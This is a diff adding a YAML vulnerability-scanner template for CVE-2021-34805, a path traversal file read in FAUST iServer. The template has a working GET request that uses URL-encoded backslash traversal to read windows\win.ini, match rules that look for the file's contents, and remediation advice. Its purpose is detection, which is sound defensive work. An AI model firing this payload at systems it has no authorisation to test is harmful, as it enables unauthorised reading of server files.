@@ -1,0 +1,55 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-faust-iserver-winini-read
+CVEId: "CVE-2021-34805"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "反斜杠 URL 编码穿越读取 win.ini"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      [fonts]
+      [extensions]
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 84
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: ''
+Lang: []
+Tags: [traversal, fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "FAUST iServer 路径穿越任意文件读取"
+    Description: |
+      FAUST iServer 对 URL 编码的反斜杠 %5c 未做归一化（CVE-2021-34805），可穿越读取 Windows 系统文件。
+      判定依据：响应回显 win.ini 固有的 [fonts]/[extensions] 配置段；正常响应不会包含 ini 内容，误报率低。
+    Solution: |
+      升级产品；统一对 %5c 与 ../ 做归一化过滤。
+  en:
+    Name: "FAUST iServer Path Traversal File Read"
+    Description: |
+      FAUST iServer fails to normalize URL-encoded backslashes %5c (CVE-2021-34805), allowing reads of Windows system files.
+      Detection: the response echoes the intrinsic [fonts]/[extensions] sections of win.ini; normal responses never contain ini content.
+    Solution: |
+      Upgrade the product; normalize %5c and ../ uniformly.
